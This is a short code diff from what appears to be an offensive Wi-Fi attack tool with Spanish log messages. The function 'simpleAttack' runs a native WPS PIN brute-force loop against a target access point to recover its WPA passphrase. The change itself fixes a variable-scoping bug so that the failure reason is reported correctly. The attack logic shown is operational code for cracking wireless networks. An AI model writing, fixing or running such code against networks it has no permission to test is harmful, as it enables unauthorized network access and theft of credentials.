@@ -4958,8 +4958,10 @@ window.simpleAttack = async function () {
         } else {
           log(`[WPS] Objetivo con WPS activo (config_methods=${n.wps_config_methods ?? '?'}, state=${n.wps_state ?? '?'}) → lanzando bucle PIN nativo AIC (mitades, P1/P2=0)…`, 'warn');
         }
+        let wpsRes = null;
         try {
           const r = await window.__invoke('aic_wps_pin_loop', { bssid, freq: freqMhz, ssid, startP1: 0, startP2: 0 });
+          wpsRes = r;
           if (r && r.success && r.credential && r.credential.psk) {
             const pin = r.pin ? ` PIN ${r.pin}` : '';
             log(`✅ WPS NATIVO: PSK recuperada de M8${pin}: ${r.credential.psk}`, 'ok');
@@ -4991,9 +4993,9 @@ window.simpleAttack = async function () {
         }
         if (window._simpleStop) throw new Error('cancelado');
         if (attackMode === 'wps') {
-          const why = r && !r.associated
+          const why = wpsRes && !wpsRes.associated
             ? 'asociación 802.11 no completada'
-            : r && /M2D/i.test(String(r.message || ''))
+            : wpsRes && /M2D/i.test(String(wpsRes.message || ''))
               ? 'el AP respondió M2D (no concede PIN en este momento)'
               : 'bucle sin PSK real';
           window.flowResult && window.flowResult(`WPS: sin PSK real — ${why}. Modo solo WPS: no se lanza el cazador automático.`);
